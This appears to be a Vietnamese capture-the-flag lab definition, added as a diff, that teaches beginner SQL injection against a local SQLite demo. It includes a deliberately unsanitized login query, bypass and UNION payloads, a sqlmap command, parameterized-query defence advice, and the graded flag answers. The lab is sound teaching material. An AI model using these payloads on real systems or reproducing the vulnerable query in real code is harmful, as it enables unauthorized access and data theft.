@@ -1,0 +1,129 @@
+# Ví dụ bài lab thực tế: SQL Injection cơ bản
+title: "Web Security: SQL Injection cơ bản"
+
+description: >
+  Khai thác lỗ hổng SQL Injection để bypass xác thực và trích xuất
+  dữ liệu từ database. Bài lab dành cho người mới bắt đầu với web security.
+
+difficulty: easy
+category: Web Security
+max_score: 80
+time_limit_minutes: 45
+order_index: 6
+is_active: true
+
+objectives:
+  - "Hiểu nguyên lý hoạt động của SQL Injection"
+  - "Bypass form đăng nhập bằng SQLi"
+  - "Trích xuất dữ liệu bằng UNION-based injection"
+
+hints:
+  - "Thử nhập dấu nháy đơn (') vào ô username để kiểm tra lỗi"
+  - "Payload bypass cơ bản: admin'-- hoặc ' OR '1'='1"
+  - "Dùng sqlmap: sqlmap -u 'http://target/login' --data 'user=a&pass=b'"
+
+instructions: |
+  ## Giới thiệu
+
+  **SQL Injection (SQLi)** là kỹ thuật tấn công chèn câu lệnh SQL độc hại
+  vào input của ứng dụng web. Đây là một trong những lỗ hổng phổ biến nhất
+  (OWASP Top 10).
+
+  ## Môi trường lab
+
+  - **Target:** Ứng dụng web demo chạy trong terminal
+  - **Công cụ:** curl, sqlmap (có sẵn trong terminal)
+
+  ## Bước 1: Dựng môi trường demo
+
+  Trong terminal, khởi động web server demo:
+
+  ```bash
+  # Tạo database SQLite demo
+  python3 -c "
+  import sqlite3
+  db = sqlite3.connect('/tmp/demo.db')
+  db.execute('CREATE TABLE users (id INT, username TEXT, password TEXT, flag TEXT)')
+  db.execute(\"INSERT INTO users VALUES (1,'admin','secret123','FLAG{sqli_bypass_done}')\")
+  db.execute(\"INSERT INTO users VALUES (2,'user1','pass456','FLAG{sqli_data_extracted}')\")
+  db.commit()
+  print('DB created at /tmp/demo.db')
+  "
+  ```
+
+  ## Bước 2: Kiểm tra lỗ hổng
+
+  Giả lập query của ứng dụng:
+
+  ```bash
+  python3 -c "
+  import sqlite3
+  user = input('Username: ')
+  pwd  = input('Password: ')
+  db = sqlite3.connect('/tmp/demo.db')
+  # QUERY LỖ HỔNG - không sanitize input!
+  q = f\"SELECT * FROM users WHERE username='{user}' AND password='{pwd}'\"
+  print('Query:', q)
+  r = db.execute(q).fetchall()
+  print('Result:', r)
+  "
+  ```
+
+  Thử username: `admin` password: `wrong` → không có kết quả.
+
+  ## Bước 3: Bypass xác thực
+
+  Nhập username: `admin'--` password: (bất kỳ)
+
+  ```
+  # Query trở thành:
+  SELECT * FROM users WHERE username='admin'--' AND password='...'
+  # Phần sau -- bị comment → bypass!
+  ```
+
+  Chạy lại với input trên và lấy **Flag 1**.
+
+  ## Bước 4: Trích xuất dữ liệu với sqlmap
+
+  ```bash
+  # Tạo file request mẫu
+  echo "GET /login?user=admin&pass=test HTTP/1.1" > /tmp/req.txt
+
+  # Chạy sqlmap (nếu có)
+  sqlmap --version
+
+  # Hoặc thủ công - UNION injection để lấy tất cả users:
+  python3 -c "
+  import sqlite3
+  db = sqlite3.connect('/tmp/demo.db')
+  # Payload UNION
+  payload = \"' UNION SELECT id,username,password,flag FROM users--\"
+  q = f\"SELECT * FROM users WHERE username='{payload}'\"
+  r = db.execute(q).fetchall()
+  for row in r: print(row)
+  "
+  ```
+
+  Tìm **Flag 2** trong kết quả.
+
+  ## Phòng thủ
+
+  Cách fix đúng — dùng **parameterized query**:
+
+  ```python
+  # SAI (dễ bị SQLi):
+  query = f"SELECT * FROM users WHERE username='{user}'"
+
+  # ĐÚNG (parameterized):
+  query = "SELECT * FROM users WHERE username=?"
+  db.execute(query, (user,))
+  ```
+
+flags:
+  - description: "Flag bypass xác thực (Bước 3)"
+    value: "FLAG{sqli_bypass_done}"
+    points: 40
+
+  - description: "Flag trích xuất dữ liệu (Bước 4)"
+    value: "FLAG{sqli_data_extracted}"
+    points: 40
